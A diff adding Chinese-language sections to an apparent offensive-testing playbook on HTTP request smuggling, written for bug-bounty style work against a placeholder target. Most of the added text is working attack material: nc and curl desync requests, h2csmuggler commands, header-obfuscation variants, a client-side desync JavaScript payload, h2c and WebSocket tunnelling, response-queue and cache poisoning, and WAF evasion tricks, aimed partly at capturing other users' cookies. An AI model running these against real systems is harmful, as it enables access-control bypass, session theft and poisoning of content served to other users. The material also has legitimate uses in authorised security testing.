@@ -144,6 +144,121 @@ Burp 侧：Repeater 切 HTTP/2 后**关掉 Inspector 的 `Update Content-Length`
 
 前端 ACL 绕过：把 3.2 的 `DET` 换成被前端 403 的 `GET /admin`——前端直连 403、走私后第二发是登录页/后台 JSON 即绕过，这条直接进得分链，权限判定交 `bfla-vertical`。会话捕获：把注入前缀做成「不完整的下一发请求头」，让真实用户请求拼进你的 body；判据是**collector 收到别人的 Cookie/Authorization**，不是收到自己的；带 `SMG<8位>` 标记 + 起止时间，收到即停，不放大。
 
+### 补充：hunt-http-smuggling 的可执行细节
+
+**CL.0 desync（后端干脆忽略 `Content-Length`）——本卡 §3.2 之外的第 4 类**
+
+```bash
+# 前端按 CL=6 收 6 字节，后端不认 CL：剩下的 SMUGGL 变成下一发的开头
+{ echo -en 'POST / HTTP/1.1\r\nHost: <TARGET>\r\nContent-Length: 6\r\nConnection: keep-alive\r\n\r\nSMUGGL'
+  sleep 2
+  echo -en 'GET /404 HTTP/1.1\r\nHost: <TARGET>\r\nConnection: close\r\n\r\n'
+} | nc -w 10 <TARGET> 443
+```
+
+判读：第二发返回的响应里出现 `SMUGGL` 相关错位（或 `/404` 的响应顺序颠倒）= CL.0 成立。这类在后端是 nginx→gunicorn、静态文件处理器、部分 Java 容器时常见。
+
+**H2.CL / H2.TE 是当下主力（用能发 H2 原始帧的工具，别用 curl/裸 socket 打 H2 前端）**
+
+```bash
+python3 h2csmuggler.py -x "https://<TARGET>" --h2cl --method GET --path "/" \
+  --smuggled-path "/api/internal/admin" --smuggled-host "<TARGET>" --delay 5
+python3 h2csmuggler.py -x "https://<TARGET>" --h2te --method POST --path "/" \
+  --body "0\r\n\r\nGET /admin HTTP/1.1\r\nHost: <TARGET>\r\n\r\n" --delay 10
+python3 h2csmuggler.py -x "https://<TARGET>" --test-all --delay 10
+python3 smuggler.py -u "https://<TARGET>/" -m POST --cl-te --timeout 15 -o /tmp/smuggler_results.txt
+```
+
+- **AWS ALB 特定**：HTTP/2 listener → HTTP/1.1 target group 时会把 `transfer-encoding` 透传给上游（H2.TE 成立），即使 `server:` 头里看不出 ALB 也要实测。
+- Burp 侧记得关 Inspector 的 `Update Content-Length`，H2 里手加 `transfer-encoding: chunked` + body `0\r\n\r\nGET /404 HTTP/1.1\r\n...` 再跟一个真实 `GET /`。
+
+**TE.TE 的四个原始变体（curl 会规范化，用 `$'...'` 或裸 socket 才发得出去）**
+
+```bash
+curl -s -X POST "https://<TARGET>/" -H $'Transfer-Encoding:\tchunked' -H 'Content-Length: 4' -d $'0\r\n\r\n' -w '%{http_code}\n'   # tab 注入
+curl -s -X POST "https://<TARGET>/" -H 'Transfer-Encoding : chunked' -H 'Content-Length: 4' -d $'0\r\n\r\n' -w '%{http_code}\n'   # 冒号前空格
+curl -s -X POST "https://<TARGET>/" -H 'Transfer-Encoding: x' -H 'Transfer-Encoding: chunked' -H 'Content-Length: 4' -d $'0\r\nSMUGGLED\r\n'   # 双头（前取首/后取末）
+curl -s -X POST "https://<TARGET>/" -H 'Transfer-Encoding: xchunked' -d $'0\r\n\r\nGET /404 HTTP/1.1\r\nHost: <TARGET>\r\n\r\n'         # 变体拼写
+```
+
+**客户端侧 desync（CSD，浏览器自己成为投毒载体）**：受害者的浏览器与代理保持 keep-alive，页面里发一个 `keepalive:true` 的 POST 带悬挂 body 字节，代理把后续同连接请求接到这些字节上。
+
+```html
+<script>
+fetch('https://<TARGET>/', {method:'POST', mode:'no-cors', keepalive:true,
+  headers:{'Content-Type':'application/x-www-form-urlencoded'},
+  body:'0\r\n\r\nGET /smuggled HTTP/1.1\r\nHost: <TARGET>\r\nConnection: close\r\n\r\n'});
+setTimeout(()=>fetch('/dashboard').then(r=>r.text()).then(t=>console.log(t.slice(0,200))),1000);
+</script>
+```
+
+前置条件：受害者与目标之间已有活跃连接池；`fetch` 不能设自定义头（靠 `no-cors` + `keepalive`）。用裸 socket 等价验证：`POST` 带 `Content-Length: 30` + `Connection: keep-alive`，紧跟 `GET /dashboard`，看第二条响应是否返回 `/smuggled` 的内容。
+
+**栈适用性（先看指纹再决定投入）**：Envoy ≥1.20 多数路径已加固（CL.TE/TE.CL 常直接 400）；老版本 nginx/HAProxy/Apache 组合、AWS ALB、部分 CDN 降级链仍是高发区。快速判活：`curl -s -X PURGE "https://<TARGET>" -w '%{http_code}'` → 405 = 通、400 = 该层严格。
+
+**HA Rank 四项打分（决定要不要写完整链）**：① `CL+TE` 同发不被 400 拒（+1）；② chunked 探测时间差 >5 s（+2）；③ `TE:\tchunked` 不被拒（+1）；④ H2.CL 报 VULNERABLE（+2）。≥3 才投入写利用。
+
+**判据红线**：错位效果必须落在**别人的请求/会话**上（自己的 follow-up 只是自证解析差异）；`triage` 只认「第二个客户端/受害者拿到我的标记」或「拿到他人 Cookie/Authorization」。
+
+### 补充：offensive-request-smuggling 的可执行细节
+
+**报头字节级混淆矩阵（前端认、后端不认的那些写法）**
+
+```text
+Transfer-Encoding : chunked    Transfer-Encoding\t: chunked    Transfer\rEncoding: chunked
+Transfer\x00Encoding: chunked  Transfer\x0bEncoding: chunked   Transfer-Encoding: chunked;q=1
+Transfer-Encoding: chunked, identity   Transfer-Encoding: identity, chunked
+Transfer-Encoding: chunked\x20\x20     Transfer-Encoding: chunked\x0d\x0a
+```
+
+**`Content-Length` 多副本（大小写 + 空格全排列，看后端取哪个）**
+
+```text
+Content-Length: 10    Content-Length: 20    Content-length: 30
+CONTENT-LENGTH: 40    Content-Length : 50
+```
+
+判定：把 10/20/30/40/50 分别当「真正的结束位置」构造后续 body，哪种能错位就是后端的取值规则。
+
+**HTTP/2 与 HTTP/3 的重复帧头**：H2 里塞重复伪头与重复 CL（`:method: POST` 之后再 `:method: GET`；`content-length: 0` 之后再来 `content-length: 50`）；HTTP/3 同理（`curl --http3 https://<TARGET>/endpoint`，先看 `curl -I | grep -i alt-svc` 是否有 h3）。降级代理常只保留其中一份。
+
+**h2c 升级走私（明文 HTTP/1.1 前端 + h2c 后端）**
+
+```http
+GET / HTTP/1.1
+Host: <TARGET>
+Connection: Upgrade, HTTP2-Settings
+Upgrade: h2c
+HTTP2-Settings: AAMAAABkAAQAAP__
+
+GET /admin HTTP/1.1
+Host: <TARGET>
+```
+
+**响应队列投毒（伪造响应给下一个用户）**——走私一段完整伪响应，不必真拿到后端权限：
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Length: 146
+Transfer-Encoding: chunked
+
+0
+
+HTTP/1.1 200 OK
+Content-Length: 30
+
+<html>Fake Response</html>
+```
+
+**慢发送绕检测 + X-Padding 绕 WAF**：请求头分三次发、每次 `sleep 2` 再发走私体（很多规则只在单包完整时命中）；前置 8KB 的 `X-Padding` 让只查前 N 字节的 WAF 漏看后段。
+
+**CONNECT 型走私**（代理允许 CONNECT 时直接打通内网）：`CONNECT internal.service:80 HTTP/1.1` + `Host: <PROXY>`，随后在同连接上发内部请求。
+
+**WebSocket 升级走私**：走私 `GET /socket HTTP/1.1` + `Upgrade: websocket` + `Connection: Upgrade` 建立隧道后，在已建立的 WS 连接里发任意 HTTP（含带 Cookie 的 `GET /admin`）——这是把「协议错位」升级为「长期通道」的常见收口。
+
+**缓存投毒链的完整形态**：走私一个 `/static/innocent.js` 请求，其响应体含攻击者 JS，前端把它缓存到该静态路径上 → 所有引用该 JS 的页面被污染（TTL 内持续）；判据同 `cache-poisoning`：换独立客户端取回并看到 `X-Cache: HIT`。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
